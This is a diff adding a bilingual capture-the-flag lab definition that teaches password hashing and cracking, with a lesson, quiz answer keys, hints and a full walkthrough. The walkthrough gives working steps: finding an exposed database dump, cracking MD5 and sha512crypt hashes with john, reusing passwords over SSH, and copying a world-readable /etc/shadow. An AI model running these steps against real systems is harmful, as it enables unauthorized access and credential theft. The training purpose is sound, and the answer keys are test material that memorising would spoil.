@@ -1,0 +1,205 @@
+id: f06-password
+path: fondamenti
+area: network
+level: facile
+score: 4
+order: 6
+tags: [hash, md5, john, shadow, password-reuse]
+guides: [password, linux-base]
+cwes: [916, 521, 530, 262]
+title: {it: "F06 · Password e hash", en: "F06 · Passwords and hashes"}
+summary:
+  it: "Un backup del database dimenticato sul sito, hash da rompere con john e una copia di /etc/shadow leggibile da tutti."
+  en: "A database backup forgotten on the website, hashes to crack with john and a world-readable copy of /etc/shadow."
+lesson:
+  it: |
+    ## Hash e cracking in breve
+    I sistemi salvano l'**hash** delle password, non la password. Per "rompere" un hash si provano molte
+    password candidate (una **wordlist**) finché l'hash coincide.
+    ```
+    john --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt hash.txt
+    john --show --format=raw-md5 hash.txt
+    ```
+    - **MD5 senza salt** (32 caratteri esadecimali): miliardi di tentativi al secondo, si rompe subito.
+    - **sha512crypt** (`$6$...`, in `/etc/shadow`): lento di proposito, ma una password debole cade lo stesso.
+    - **yescrypt** (`$y$...`): ancora più lento; con password robuste è praticamente impossibile.
+
+    ## /etc/shadow
+    Contiene gli hash degli utenti del sistema ed è leggibile **solo da root**. Una sua copia leggibile da
+    tutti è un regalo: si unisce a `/etc/passwd` con `unshadow` e si passa a john.
+
+    ## Riuso delle password
+    Le persone usano la stessa password ovunque. Una password trovata in un'applicazione web va **sempre**
+    provata su SSH, FTP, sugli altri utenti e per `su`.
+
+    La guida *Password e hash* approfondisce tutto questo.
+  en: |
+    ## Hashes and cracking in short
+    Systems store the password **hash**, not the password. To "crack" a hash you try many candidate
+    passwords (a **wordlist**) until the hash matches.
+    ```
+    john --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt hash.txt
+    john --show --format=raw-md5 hash.txt
+    ```
+    - **Unsalted MD5** (32 hex characters): billions of guesses per second, cracked at once.
+    - **sha512crypt** (`$6$...`, in `/etc/shadow`): slow on purpose, but a weak password still falls.
+    - **yescrypt** (`$y$...`): even slower; with strong passwords it is practically impossible.
+
+    ## /etc/shadow
+    It holds the system users' hashes and is readable **by root only**. A world-readable copy is a gift:
+    merge it with `/etc/passwd` using `unshadow` and feed it to john.
+
+    ## Password reuse
+    People use the same password everywhere. A password found in a web application must **always** be
+    tried on SSH, FTP, other users and `su`.
+
+    The *Passwords and hashes* guide covers all of this in depth.
+briefing:
+  it: |
+    *Studio Ferri Assicurazioni* ha un'intranet su **10.66.16.10**. Ti hanno chiesto di verificare quanto
+    sono robuste le password dei dipendenti, partendo da zero: nessuna credenziale.
+
+    Obiettivi:
+    1. entra nel server con l'account di un dipendente (flag nella sua home);
+    2. diventa l'utente **amministratore** (flag nella sua home).
+  en: |
+    *Studio Ferri Assicurazioni* runs an intranet on **10.66.16.10**. You were asked to check how strong
+    the employees' passwords are, starting from nothing: no credentials.
+
+    Goals:
+    1. get into the server with an employee account (flag in their home);
+    2. become the **amministratore** user (flag in their home).
+networks:
+  - {name: lan, subnet: 10.66.16.0/24, attacker: true}
+hosts:
+  - {name: intranet, build: intranet, hostname: intranet, ips: {lan: 10.66.16.10}, mem_mb: 48, cpus: 0.5}
+flags:
+  - {id: user, title: {it: "Accesso come dipendente", en: "Employee access"}, points: 25, host: intranet, path: /home/sferri/user.txt, owner: "sferri:sferri", mode: "0600"}
+  - {id: admin, title: {it: "Utente amministratore", en: "Administrator user"}, points: 35, host: intranet, path: /home/amministratore/flag.txt, owner: "amministratore:amministratore", mode: "0600"}
+questions:
+  - {id: algo, points: 5, prompt: {it: "Con quale algoritmo sono salvate le password nel backup del database?", en: "Which algorithm protects the passwords in the database backup?"}, answers: ["md5", "raw-md5", "md5 senza salt", "unsalted md5"]}
+  - {id: sferri, points: 5, prompt: {it: "Qual è la password di sferri?", en: "What is sferri's password?"}, answers: ["ferrari"]}
+  - {id: shadow, points: 10, prompt: {it: "Che tipo di hash hanno sferri e amministratore nella copia di shadow (prefisso $6$)?", en: "Which hash type do sferri and amministratore have in the shadow copy ($6$ prefix)?"}, answers: ["sha512crypt", "sha512", "sha-512", "sha512-crypt", "sha512 crypt"]}
+hints:
+  - {cost: 3, text: {it: "Il sito ha una cartella non linkata: `gobuster dir -u http://10.66.16.10/ -w /usr/share/wordlists/dirb/common.txt`.", en: "The site has an unlinked folder: `gobuster dir -u http://10.66.16.10/ -w /usr/share/wordlists/dirb/common.txt`."}}
+  - {cost: 5, text: {it: "Gli hash del dump sono MD5: salvali in un file e usa `john --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt`. La homepage dice che le credenziali sono le stesse dei server.", en: "The dump hashes are MD5: save them to a file and use `john --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt`. The home page says server credentials are the same."}}
+  - {cost: 10, text: {it: "Dentro il server cerca backup leggibili in `/var/backups`. `unshadow /etc/passwd shadow.bak > h.txt` e poi john con rockyou.", en: "Inside the server look for readable backups in `/var/backups`. `unshadow /etc/passwd shadow.bak > h.txt` then john with rockyou."}}
+solution:
+  it: |
+    ## 1. Ricognizione
+    ```
+    nmap -sV 10.66.16.10
+    ```
+    Porte 22 (SSH) e 80 (HTTP). La homepage dice una cosa importante: *"per l'accesso ai server usate le
+    stesse credenziali del gestionale"*. È un invito a cercare le credenziali del gestionale.
+
+    ## 2. Il backup dimenticato
+    ```
+    gobuster dir -u http://10.66.16.10/ -w /usr/share/wordlists/dirb/common.txt
+    curl http://10.66.16.10/backup/
+    curl http://10.66.16.10/backup/utenti.sql
+    ```
+    Il dump contiene la tabella `utenti` con la colonna `password_md5`: hash **MD5** senza salt.
+
+    ## 3. Rompere gli MD5
+    ```
+    curl -s http://10.66.16.10/backup/utenti.sql | grep -oE "'[a-z]+','[^']+','[0-9a-f]{32}'" \
+      | awk -F"'" '{print $2":"$6}' > md5.txt
+    john --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt md5.txt
+    john --show --format=raw-md5 md5.txt
+    ```
+    Cade quello di **sferri**: `ferrari`. Gli altri due sono valori casuali: non sono in nessuna wordlist,
+    ed è giusto così (una password casuale e lunga resiste anche a un MD5).
+
+    ## 4. Riuso della password
+    ```
+    ssh sferri@10.66.16.10        # password: ferrari
+    cat ~/user.txt
+    ```
+
+    ## 5. La copia di shadow
+    ```
+    ls -la /var/backups
+    cat /var/backups/shadow.bak
+    ```
+    `shadow.bak` è leggibile da tutti (`-rw-r--r--`). sferri e amministratore hanno hash `$6$...`
+    (**sha512crypt**), mrossi `$y$...` (yescrypt, molto più lento). Copia i file sulla tua macchina (o
+    lancia john direttamente se fosse installato) — dal tuo terminale attaccante:
+    ```
+    scp sferri@10.66.16.10:/var/backups/shadow.bak .
+    scp sferri@10.66.16.10:/etc/passwd passwd.txt
+    unshadow passwd.txt shadow.bak > h.txt
+    john --format=sha512crypt --wordlist=/usr/share/wordlists/rockyou.txt h.txt
+    ```
+    In pochi secondi: `amministratore:juventus`. (yescrypt di mrossi, invece, non cade in tempi utili.)
+
+    ## 6. Diventare amministratore
+    ```
+    su amministratore             # password: juventus
+    cat ~/flag.txt
+    ```
+
+    ## Cosa ha sbagliato lo studio
+    - un backup del database **dentro la cartella del sito**;
+    - password salvate con **MD5 senza salt** e password **deboli** (`ferrari`, `juventus`);
+    - la stessa password per il gestionale e per il server;
+    - una copia di `/etc/shadow` **leggibile da tutti**.
+  en: |
+    ## 1. Recon
+    ```
+    nmap -sV 10.66.16.10
+    ```
+    Ports 22 (SSH) and 80 (HTTP). The home page says something important: *"for server access use the same
+    credentials as the management app"*. It is an invitation to look for those credentials.
+
+    ## 2. The forgotten backup
+    ```
+    gobuster dir -u http://10.66.16.10/ -w /usr/share/wordlists/dirb/common.txt
+    curl http://10.66.16.10/backup/
+    curl http://10.66.16.10/backup/utenti.sql
+    ```
+    The dump holds the `utenti` table with a `password_md5` column: unsalted **MD5** hashes.
+
+    ## 3. Cracking the MD5s
+    ```
+    curl -s http://10.66.16.10/backup/utenti.sql | grep -oE "'[a-z]+','[^']+','[0-9a-f]{32}'" \
+      | awk -F"'" '{print $2":"$6}' > md5.txt
+    john --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt md5.txt
+    john --show --format=raw-md5 md5.txt
+    ```
+    **sferri**'s falls: `ferrari`. The other two are random values: they are in no wordlist, as it should be
+    (a long random password resists even MD5).
+
+    ## 4. Password reuse
+    ```
+    ssh sferri@10.66.16.10        # password: ferrari
+    cat ~/user.txt
+    ```
+
+    ## 5. The shadow copy
+    ```
+    ls -la /var/backups
+    cat /var/backups/shadow.bak
+    ```
+    `shadow.bak` is world-readable (`-rw-r--r--`). sferri and amministratore have `$6$...` hashes
+    (**sha512crypt**), mrossi `$y$...` (yescrypt, much slower). Copy the files to your machine — from your
+    attacker terminal:
+    ```
+    scp sferri@10.66.16.10:/var/backups/shadow.bak .
+    scp sferri@10.66.16.10:/etc/passwd passwd.txt
+    unshadow passwd.txt shadow.bak > h.txt
+    john --format=sha512crypt --wordlist=/usr/share/wordlists/rockyou.txt h.txt
+    ```
+    In a few seconds: `amministratore:juventus`. (mrossi's yescrypt, instead, does not fall in useful time.)
+
+    ## 6. Becoming amministratore
+    ```
+    su amministratore             # password: juventus
+    cat ~/flag.txt
+    ```
+
+    ## What the firm got wrong
+    - a database backup **inside the web root**;
+    - passwords stored as **unsalted MD5**, and **weak** passwords (`ferrari`, `juventus`);
+    - the same password for the web app and the server;
+    - a **world-readable** copy of `/etc/shadow`.
